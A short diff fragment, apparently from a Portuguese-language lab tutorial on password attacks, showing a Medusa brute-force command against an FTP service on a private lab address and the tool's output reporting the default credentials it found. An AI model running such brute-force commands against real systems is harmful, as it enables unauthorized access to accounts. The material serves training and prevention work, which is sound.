@@ -68,6 +68,8 @@ de prevenção.
        - ** medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6**
 
   A mensagem a seguir mostra o usuário e a senha de entrada:
+
+  
   027-01-02 12:18:40 ACCOUNT FOUND: **[ftp]** Host: **192.168.56.102** User: **msfadmin** Password: **msfadmin** [SUCCESS]
 
   
